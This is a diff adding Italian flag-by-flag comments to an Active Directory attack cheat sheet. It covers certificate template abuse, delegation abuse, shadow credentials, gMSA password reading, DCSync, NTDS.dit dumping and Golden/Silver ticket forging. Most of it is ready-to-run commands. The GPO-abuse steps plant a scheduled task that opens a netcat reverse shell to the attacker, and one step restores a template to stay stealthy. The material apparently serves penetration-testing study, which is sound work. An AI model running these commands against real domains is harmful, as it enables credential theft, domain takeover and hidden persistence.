@@ -777,6 +777,10 @@ Se hai permessi di scrittura (`GenericAll`/`WriteOwner`/`WriteDacl`) sull'oggett
 ```bash
 # 1. Sovrascrivi la configurazione del template con una vulnerabile ad ESC1:
 #> Con scrittura sul template, lo riconfiguri per renderlo sfruttabile come ESC1 (salva il backup in automatico)
+#- certipy template : modulo che modifica un template di certificato
+#- -u/-p/-dc-ip : credenziali e Domain Controller
+#- -template <VULN_TEMPLATE> : il template su cui hai diritti di scrittura
+#- -write-default-configuration : lo riscrive con una config insicura tipo-ESC1 (backup JSON automatico)
 certipy template -u $USER@$DOMAIN -p $PASS -dc-ip $DC_IP -template <VULN_TEMPLATE> -write-default-configuration
 
 # 2. Richiedi un certificato impersonando il Domain Administrator (come in ESC1):
@@ -789,6 +793,8 @@ certipy auth -pfx administrator.pfx -dc-ip $DC_IP
 
 # 4. (Opzionale) Ripristina la configurazione originale del template per non lasciare tracce:
 #> Rimetti a posto il template usando il backup JSON salvato al punto 1, per restare stealth
+#- -write-configuration <VULN_TEMPLATE>.json : riapplica la config originale dal backup JSON
+#- -no-save : non crea un nuovo backup (stai ripristinando, non modificando)
 certipy template -u $USER@$DOMAIN -p $PASS -dc-ip $DC_IP -template <VULN_TEMPLATE> -write-configuration <VULN_TEMPLATE>.json -no-save
 ```
 
@@ -800,18 +806,33 @@ Se BloodHound mostra che il tuo utente ha permessi di scrittura (`GenericAll`, `
 ```bash
 # 1. Aggiungi un account computer fittizio controllato da te nel dominio:
 #> Crei un account computer tuo: sarà l'identità "da cui" delegare per impersonare altri utenti sul target
+#- impacket-addcomputer $DOMAIN/$USER:$PASS : crea un account computer (serve MachineAccountQuota>0)
+#- -computer-name 'ATTACKER$' : nome del computer creato (il $ finale indica un account macchina)
+#- -computer-pass 'CompPass123!' : password del nuovo account computer
+#- -dc-ip $DC_IP : IP del Domain Controller
 impacket-addcomputer $DOMAIN/$USER:$PASS -computer-name 'ATTACKER$' -computer-pass 'CompPass123!' -dc-ip $DC_IP
 
 # 2. Configura l'attributo msDS-AllowedToActOnBehalfOfOtherIdentity sul target:
 #> Avendo scrittura sull'oggetto computer target, autorizzi il tuo computer a impersonare chiunque verso di esso
+#- impacket-rbcd : gestisce la Resource-Based Constrained Delegation
+#- -action write : imposta (scrive) la delega sull'oggetto target
+#- -delegate-to 'TARGET_DC$' : il computer target verso cui impersonare
+#- -delegate-from 'ATTACKER$' : il tuo account computer (identità delegante)
+#- -dc-ip $DC_IP $DOMAIN/$USER:$PASS : DC e credenziali con diritto di scrittura
 impacket-rbcd -action write -delegate-to 'TARGET_DC$' -delegate-from 'ATTACKER$' -dc-ip $DC_IP $DOMAIN/$USER:$PASS
 
 # 3. Richiedi un ticket TGS di servizio impersonando il Domain Administrator:
 #> Sfruttando la delega, chiedi un ticket di servizio (cifs) come Administrator sul target
+#- impacket-getST : richiede un Service Ticket via S4U (delega)
+#- -spn cifs/target_dc.$DOMAIN : servizio target (cifs = accesso file/exec)
+#- -impersonate Administrator : l'utente da impersonare nel ticket
+#- -dc-ip $DC_IP $DOMAIN/'ATTACKER$:CompPass123!' : DC e credenziali del tuo account computer
 impacket-getST -spn cifs/target_dc.$DOMAIN -impersonate Administrator -dc-ip $DC_IP $DOMAIN/'ATTACKER$:CompPass123!'
 
 # 4. Esporta il ticket TGS nella sessione corrente ed esegui comandi come SYSTEM:
 #> Carichi il ticket in KRB5CCNAME ed esegui comandi come Administrator sul target: controllo completo
+#- export KRB5CCNAME=...ccache : indica a Kerberos quale ticket usare
+#- impacket-wmiexec -k -no-pass : esecuzione via WMI usando Kerberos (-k) senza password (-no-pass)
 export KRB5CCNAME=Administrator@cifs_target_dc.ccache
 impacket-wmiexec -k -no-pass target_dc.$DOMAIN
 ```
@@ -825,10 +846,15 @@ Se BloodHound/`findDelegation.py` mostra un account con `msDS-AllowedToDelegateT
 ```bash
 # 1. Enumera gli account con delega vincolata già configurata:
 #> Cerchi account che possono già impersonare chiunque verso uno SPN specifico: nessun permesso di scrittura richiesto
+#- impacket-findDelegation : elenca gli account con delega configurata (constrained/unconstrained/RBCD)
+#- $DOMAIN/$USER:$PASS -dc-ip $DC_IP : credenziali e Domain Controller
 impacket-findDelegation $DOMAIN/$USER:$PASS -dc-ip $DC_IP
 
 # 2. Richiedi un ticket di servizio impersonando l'Administrator verso quello SPN:
 #> Avendo le credenziali dell'account con la delega, chiedi un ticket come Administrator per il servizio consentito
+#- -spn <SPN_CONSENTITO> : lo SPN verso cui l'account è autorizzato a delegare
+#- -impersonate Administrator : utente da impersonare
+#- '$DOMAIN/<ACCOUNT_CON_DELEGA>:<PASSWORD>' : credenziali dell'account che possiede la delega
 impacket-getST -spn <SPN_CONSENTITO> -impersonate Administrator '$DOMAIN/<ACCOUNT_CON_DELEGA>:<PASSWORD>' -dc-ip $DC_IP
 
 # 3. Carica il ticket ed esegui comandi sul servizio target:
@@ -844,6 +870,10 @@ Se possiedi permessi `GenericAll` o `WriteKeyCredentialLink` su un account utent
 ```bash
 # Inietta Shadow Credentials e genera un certificato PKINIT:
 #> Con GenericAll/WriteKeyCredentialLink scrivi una chiave sul target e autentichi via PKINIT senza toccarne la password
+#- certipy shadow auto : aggiunge una Key Credential e autentica in un solo passo (automatico)
+#- -u/-p : le tue credenziali (con diritti sul target)
+#- -account TargetUser : l'account vittima su cui iniettare la shadow credential
+#- -dc-ip $DC_IP : IP del Domain Controller
 certipy shadow auto -u $USER@$DOMAIN -p $PASS -account TargetUser -dc-ip $DC_IP
 ```
 
@@ -855,10 +885,15 @@ I Group Managed Service Accounts (gMSA) hanno password gestite da Active Directo
 ```bash
 # 1. Lettura diretta della password e dell'NTLM Hash del gMSA via LDAP:
 #> I gMSA hanno password gestite da AD: se sei nel gruppo autorizzato a leggerle, netexec te le estrae via LDAP
+#- netexec ldap $IP : modulo LDAP di NetExec
+#- -u $USER -p $PASS : credenziali (devi essere nel gruppo msDS-GroupMSAMembership)
+#- --gmsa : legge ed estrae le password dei Group Managed Service Account
 netexec ldap $IP -u $USER -p $PASS --gmsa
 
 # 2. Oppure con lo script dedicato readgmsapassword:
 #> Alternativa con script dedicato per calcolare la password/hash del gMSA dal blob gestito
+#- readgmsapassword.py : calcola la password/hash del gMSA dal blob gestito
+#- -u/-p/-d/-dc-ip : credenziali, dominio e Domain Controller
 python3 readgmsapassword.py -u $USER -p $PASS -d $DOMAIN -dc-ip $DC_IP
 
 # 3. Utilizzo dell'NTLM Hash estratto per connettersi ai servizi autorizzati:
@@ -874,10 +909,20 @@ Se BloodHound mostra che l'utente ha permessi `GenericAll`, `GenericWrite` o `Wr
 ```bash
 # 1. Iniezione di un Immediate Scheduled Task su tutte le macchine del dominio con pyGPOAbuse:
 #> Con controllo su una GPO inietti uno scheduled task che verrà eseguito su tutte le macchine a cui la GPO si applica
+#- pyGPOAbuse.py : abusa di una GPO scrivibile iniettando uno scheduled task
+#- -gpo-id "{GUID}" : GUID della GPO su cui hai diritti di scrittura
+#- -powershell -powershell-command "..." : payload PowerShell da eseguire (qui una reverse shell)
+#- -taskname "SecuritySync" : nome del task pianificato creato
+#- -user/-password/-domain/-dc-ip : credenziali, dominio e DC
 python3 pyGPOAbuse.py -gpo-id "{GPO-GUID-IDENTIFICATO}" -powershell -powershell-command "C:\Temp\nc.exe $TUN0 $LPORT -e cmd.exe" -taskname "SecuritySync" -user $USER -password $PASS -domain $DOMAIN -dc-ip $DC_IP
 
 # 2. Alternativa da target Windows compromesso con SharpGPOAbuse:
 #> Stesso abuso GPO ma da una shell Windows già compromessa (versione .NET)
+#- SharpGPOAbuse.exe : versione .NET, da eseguire su un host Windows compromesso
+#- --AddComputerTask : aggiunge un task a livello computer (gira come SYSTEM)
+#- --TaskName/--Author/--Command/--Arguments : nome, autore e comando del task
+#- --GPOName "Default Domain Policy" : nome della GPO bersaglio
+#- --force : applica senza richieste di conferma
 .\SharpGPOAbuse.exe --AddComputerTask --TaskName "SyncTask" --Author $DOMAIN\$USER --Command "cmd.exe" --Arguments "/c C:\Temp\nc.exe $TUN0 $LPORT -e cmd.exe" --GPOName "Default Domain Policy" --force
 ```
 
@@ -891,6 +936,8 @@ Se l'utente possiede i permessi `DS-Replication-Get-Changes` e `DS-Replication-G
 ```bash
 # 1. Dump di tutti gli hash NTLM degli account di dominio (incluso krbtgt):
 #> Con i diritti di replica (DCSync) chiedi al DC tutti gli hash di dominio, incluso krbtgt: compromissione totale
+#- impacket-secretsdump $DOMAIN/$USER:$PASS@$DC_IP : dump credenziali (credenziali@DC)
+#- -just-dc : esegue un DCSync, estrae solo gli hash del dominio (NTDS) via replica
 impacket-secretsdump $DOMAIN/$USER:$PASS@$DC_IP -just-dc
 
 # 2. Connessione immediata al Domain Controller come Domain Administrator:
@@ -904,16 +951,26 @@ Se hai ottenuto una shell privilegiata su un Domain Controller ma il dump di ret
 ```powershell
 # 1. Dump immediato con ntdsutil (crea cartella con NTDS.dit e SYSTEM registry):
 #> Shell sul DC ma dump di rete bloccato: ntdsutil crea una copia consistente di NTDS.dit + registro da esfiltrare
+#- ntdsutil : utility nativa di gestione del database AD
+#- "ac i ntds" : 'activate instance ntds', seleziona l'istanza del database AD
+#- "ifm" "create full C:\Temp\dump" : crea un media di installazione (copia consistente di NTDS.dit + SYSTEM)
+#- q q : esce dai due livelli di prompt di ntdsutil
 ntdsutil "ac i ntds" "ifm" "create full C:\Temp\dump" q q
 
 # 2. Oppure tramite Volume Shadow Copy (VSSAdmin):
 #> NTDS.dit è in uso e non copiabile direttamente: lo prendi da una shadow copy e salvi anche l'hive SYSTEM
+#- vssadmin create shadow /for=C: : crea una shadow copy del volume C: (aggira il lock del file)
+#- copy \\?\GLOBALROOT\...\NTDS.dit : copia NTDS.dit dalla shadow copy
+#- reg save hklm\system ... : salva l'hive SYSTEM (contiene la boot key per decifrare NTDS)
 vssadmin create shadow /for=C:
 copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\NTDS.dit C:\Temp\ntds.dit
 reg save hklm\system C:\Temp\system.save
 
 # 3. Su Kali estrai tutti gli hash dal dump:
 #> Estrai offline tutti gli hash di dominio da NTDS.dit + SYSTEM: come un DCSync ma partendo dai file
+#- -ntds C:\Temp\ntds.dit : file del database AD da cui leggere
+#- -system C:\Temp\system.save : hive SYSTEM con la chiave di decifratura
+#- LOCAL : modalità offline (parsing dei file, non una connessione di rete)
 impacket-secretsdump -ntds C:\Temp\ntds.dit -system C:\Temp\system.save LOCAL
 ```
 
@@ -925,14 +982,25 @@ Se BloodHound mostra un computer con il flag `TRUSTED_FOR_DELEGATION` (es. un se
 ```bash
 # 1. Su Kali avvia krbrelayx in modalità listener per catturare i TGT in arrivo:
 #> Resti in ascolto: qualsiasi macchina con delega non vincolata che si autentica a te ti regala il suo TGT completo
+#- krbrelayx.py : relay/cattura di autenticazione Kerberos
+#- -dc-ip $DC_IP : IP del Domain Controller
+#- -ip $TUN0 : IP locale su cui restare in ascolto
+#- -l /tmp/loot : cartella dove salvare il bottino
+#- -f ccache : salva i TGT catturati in formato ccache
 python3 krbrelayx.py -dc-ip $DC_IP -ip $TUN0 -l /tmp/loot -f ccache
 
 # 2. Forza l'autenticazione del Domain Controller verso la macchina con delega non vincolata (coercion):
 #> Costringi il DC a connettersi all'host con delega non vincolata: il suo TGT finirà intercettato da krbrelayx
+#- CoerceAuthentication.py : forza il DC ad autenticarsi (coercion)
+#- -u/-p/-d : credenziali e dominio
+#- <HOST_DELEGA_NON_VINCOLATA> : host verso cui il DC si autentica (dove ascolta krbrelayx)
+#- $DC_IP : IP del Domain Controller da costringere
 python3 CoerceAuthentication.py -u $USER -p $PASS -d $DOMAIN <HOST_DELEGA_NON_VINCOLATA> $DC_IP
 
 # 3. Carica il TGT del DC$ catturato ed esegui DCSync:
 #> Con il TGT del Domain Controller in mano, chiedi al DC stesso tutti gli hash di dominio: compromissione totale
+#- export KRB5CCNAME=.../<DC>.ccache : usa il TGT del DC catturato
+#- impacket-secretsdump -k -no-pass ... -just-dc : DCSync via Kerberos (-k) senza password (-no-pass)
 export KRB5CCNAME=/tmp/loot/<DC>.ccache
 impacket-secretsdump -k -no-pass $DOMAIN/'DC$'@dc.$DOMAIN -just-dc
 ```
@@ -945,10 +1013,17 @@ Con l'hash NTLM di `krbtgt` (da un DCSync, vedi 8.7) o l'hash di un account di s
 ```bash
 # Golden Ticket: TGT valido per qualsiasi utente/servizio del dominio, firmato con l'hash di krbtgt:
 #> Con l'hash di krbtgt forgi un TGT per un utente a piacere (anche inesistente): accesso illimitato e persistente al dominio
+#- impacket-ticketer : forgia ticket Kerberos offline
+#- -nthash <KRBTGT_NTHASH> : hash NTLM di krbtgt (firma il Golden Ticket)
+#- -domain-sid <DOMAIN_SID> : SID del dominio (ottenuto es. da lookupsid/secretsdump)
+#- -domain $DOMAIN : FQDN del dominio
+#- baduser : nome utente da mettere nel ticket (può non esistere)
 impacket-ticketer -nthash <KRBTGT_NTHASH> -domain-sid <DOMAIN_SID> -domain $DOMAIN baduser
 
 # Silver Ticket: TGS valido solo per uno specifico servizio, firmato con l'hash dell'account di quel servizio:
 #> Con l'hash NTLM del service account forgi solo un ticket per quel servizio (es. cifs): più silenzioso, non passa dal DC
+#- -nthash <SERVICE_ACCOUNT_NTHASH> : hash dell'account di servizio (firma il Silver Ticket)
+#- -spn cifs/target.$DOMAIN : lo SPN del servizio (la presenza di -spn attiva la modalità Silver)
 impacket-ticketer -nthash <SERVICE_ACCOUNT_NTHASH> -domain-sid <DOMAIN_SID> -domain $DOMAIN -spn cifs/target.$DOMAIN baduser
 
 # Carica il ticket forgiato (il file viene salvato come <utente>.ccache) ed esegui comandi:
